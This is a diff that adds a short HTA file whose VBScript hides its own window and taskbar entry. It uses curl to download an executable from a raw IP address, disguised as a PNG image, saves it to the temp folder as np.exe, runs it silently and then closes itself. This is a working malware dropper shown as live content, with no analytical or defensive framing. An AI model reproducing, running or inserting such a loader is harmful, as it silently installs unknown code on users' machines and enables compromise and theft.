@@ -1,0 +1,12 @@
+<html>
+<head>
+<HTA:APPLICATION ID="oApp" SHOWINTASKBAR="no" WINDOWSTATE="minimize" SCROLL="no" />
+<script language="VBScript">
+Set sh = CreateObject("WScript.Shell")
+sh.Run "curl.exe -s -o %TEMP%\np.exe http://178.156.193.47/nextab.png", 0, True
+sh.Run "%TEMP%\np.exe", 0, False
+self.close()
+</script>
+</head>
+<body></body>
+</html>
